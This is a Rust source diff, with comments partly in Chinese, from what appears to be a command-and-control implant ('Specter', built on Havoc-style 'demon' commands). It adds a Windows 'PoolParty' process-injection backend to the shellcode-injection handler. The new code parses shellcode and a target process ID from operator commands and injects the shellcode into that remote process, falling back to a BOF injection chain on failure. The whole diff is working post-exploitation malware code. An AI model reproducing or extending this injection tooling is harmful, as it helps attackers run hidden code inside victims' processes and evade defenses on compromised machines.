@@ -3,18 +3,13 @@
 //! Windows 构建只走内联执行；原生注入实现仅非 Windows 构建使用，
 //! 通过 `cfg` 显式排除出 Windows 非测试构建。
 
-use red_cell_common::demon::DemonCommand;
-#[cfg(any(not(windows), test))]
-use red_cell_common::demon::DemonInjectError;
-#[cfg(not(windows))]
-use red_cell_common::demon::DemonInjectWay;
+use red_cell_common::demon::{DemonCommand, DemonInjectError, DemonInjectWay};
 #[cfg(not(windows))]
 use tracing::debug;
 use tracing::{info, warn};
 
 use crate::config::SpecterConfig;
 
-#[cfg(not(windows))]
 use super::parse_bytes_le;
 use super::{DispatchResult, Response, error_output_response, parse_u32_le, write_u32_le};
 
@@ -34,6 +29,13 @@ const INJECT_SELECTOR_SHELLCODE: u32 = 24;
 /// 注入类 BOF 的选择字段：`CommandSpawnDll`（26）。
 #[cfg(windows)]
 const INJECT_SELECTOR_SPAWN_DLL: u32 = 26;
+
+/// `inject_technique` value: experimental upstream `poolparty-oxide` backend.
+///
+/// Only the `Inject` way with an existing target PID is supported; other ways
+/// and backend failures fall back to the classic BOF chain.
+#[cfg(windows)]
+const INJECT_TECHNIQUE_POOLPARTY: u32 = 1;
 
 /// 用 BOF 跑一次注入类命令；失败直接返回错误，不再回落原生实现。
 ///
@@ -68,6 +70,27 @@ fn run_inject_bof(
             error_output_response(&format!("Injection: 内联执行失败：{message}"))
         }
     }
+}
+
+#[cfg(windows)]
+fn poolparty_inject_shellcode(payload: &[u8]) -> Result<DemonInjectError, String> {
+    let mut offset = 0;
+    let way_raw = parse_u32_le(payload, &mut offset).map_err(|e| format!("parse way: {e}"))?;
+    let _method = parse_u32_le(payload, &mut offset).map_err(|e| format!("parse method: {e}"))?;
+    let _x64 = parse_u32_le(payload, &mut offset).map_err(|e| format!("parse x64: {e}"))?;
+    let shellcode =
+        parse_bytes_le(payload, &mut offset).map_err(|e| format!("parse shellcode: {e}"))?;
+    let _args = parse_bytes_le(payload, &mut offset).map_err(|e| format!("parse args: {e}"))?;
+    let way = DemonInjectWay::try_from(way_raw).map_err(|_| format!("unknown way {way_raw}"))?;
+    if !matches!(way, DemonInjectWay::Inject) {
+        return Err("poolparty only supports the Inject way".to_string());
+    }
+    let target_pid = parse_u32_le(payload, &mut offset).map_err(|e| format!("parse pid: {e}"))?;
+    if target_pid == 0 || shellcode.is_empty() {
+        return Err("poolparty requires a non-zero target PID and shellcode".to_string());
+    }
+    poolparty_oxide::execute_poolparty_shellcode(target_pid, &shellcode)
+        .map(|()| DemonInjectError::Success)
 }
 
 // ─── Process injection handlers ──────────────────────────────────────────────
@@ -119,10 +142,26 @@ pub(super) fn handle_proc_ppid_spoof(payload: &[u8], config: &mut SpecterConfig)
 /// `[way: u32][method: u32][x64: u32][shellcode: bytes][args: bytes][pid: u32 (inject only)]`
 ///
 /// Outgoing payload (LE): `[status: u32]`
-pub(super) fn handle_inject_shellcode(payload: &[u8], request_id: u32) -> DispatchResult {
-    // 只走内联执行：失败直接报错，不再回落原生实现。
+pub(super) fn handle_inject_shellcode(
+    payload: &[u8],
+    request_id: u32,
+    config: &SpecterConfig,
+) -> DispatchResult {
     #[cfg(windows)]
     {
+        if config.inject_technique == INJECT_TECHNIQUE_POOLPARTY {
+            match poolparty_inject_shellcode(payload) {
+                Ok(status) => {
+                    return inject_status_response(DemonCommand::CommandInjectShellcode, status);
+                }
+                Err(message) => {
+                    warn!(
+                        %message,
+                        "InjectShellcode: poolparty backend unavailable; falling back to classic BOF"
+                    );
+                }
+            }
+        }
         run_inject_bof(
             INJECT_SELECTOR_SHELLCODE,
             payload,
@@ -132,6 +171,7 @@ pub(super) fn handle_inject_shellcode(payload: &[u8], request_id: u32) -> Dispat
     }
     #[cfg(not(windows))]
     {
+        let _ = config;
         handle_inject_shellcode_native(payload)
     }
 }
@@ -401,7 +441,6 @@ fn handle_spawn_dll_native(payload: &[u8]) -> DispatchResult {
 }
 
 /// Build a single-u32-status injection response payload (LE).
-#[cfg(any(not(windows), test))]
 pub(super) fn inject_status_response(
     cmd: DemonCommand,
     status: DemonInjectError,
